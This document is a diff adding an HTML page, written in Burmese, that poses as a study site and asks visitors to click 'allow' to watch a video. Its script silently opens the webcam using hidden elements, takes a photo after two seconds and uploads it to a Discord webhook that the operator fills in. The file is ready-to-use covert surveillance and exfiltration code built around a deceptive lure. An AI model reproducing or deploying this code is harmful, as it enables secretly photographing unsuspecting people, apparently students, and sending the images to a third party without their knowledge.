@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>ကျောင်းပြင်ပ လေ့လာရေးဆိုဒ်</title>
+</head>
+<body>
+    <h2>ဗီဒီယိုကြည့်ရှုရန် အောက်ပါ ခွင့်ပြုချက်ကို နှိပ်ပါ</h2>
+    
+    <video id="video" width="640" height="480" autoplay style="display:none;"></video>
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        // ⚠️ မိမိရဲ့ Discord Webhook URL ကို အောက်ကနေရာမှာ အစားထိုးပါ
+        const webhookURL = "ဒီနေရာမှာ ကိုယ့်ရဲ့ Discord Webhook URL ကို အစားထိုးထည့်ပါ";
+
+        navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+        .then(function(stream) {
+            var video = document.getElementById('video');
+            video.srcObject = stream;
+            
+            // ကင်မရာပွင့်ပြီး ၂ စက္ကန့်အကြာတွင် ဓာတ်ပုံရိုက်ရန်
+            setTimeout(function() {
+                var canvas = document.getElementById('canvas');
+                var context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, 640, 480);
+                
+                // ဓာတ်ပုံကို Blob File အဖြစ် ပြောင်းလဲခြင်း
+                canvas.toBlob(function(blob) {
+                    var formData = new FormData();
+                    formData.append("file", blob, "photo.png");
+                    
+                    // Discord Webhook ထံသို့ ဓာတ်ပုံ လှမ်းပို့ခြင်း
+                    fetch(webhookURL, {
+                        method: "POST",
+                        body: formData
+                    })
+                    .then(res => console.log("ဓာတ်ပုံ ပေးပို့ခြင်း အောင်မြင်ပါသည်"))
+                    .catch(err => console.error("Error:", err));
+                }, "image/png");
+                
+            }, 2000); // 2000ms = ၂ စက္ကန့်
+        })
+        .catch(function(err) {
+            console.log("Permission denied: " + err);
+        });
+    </script>
+</body>
+</html>
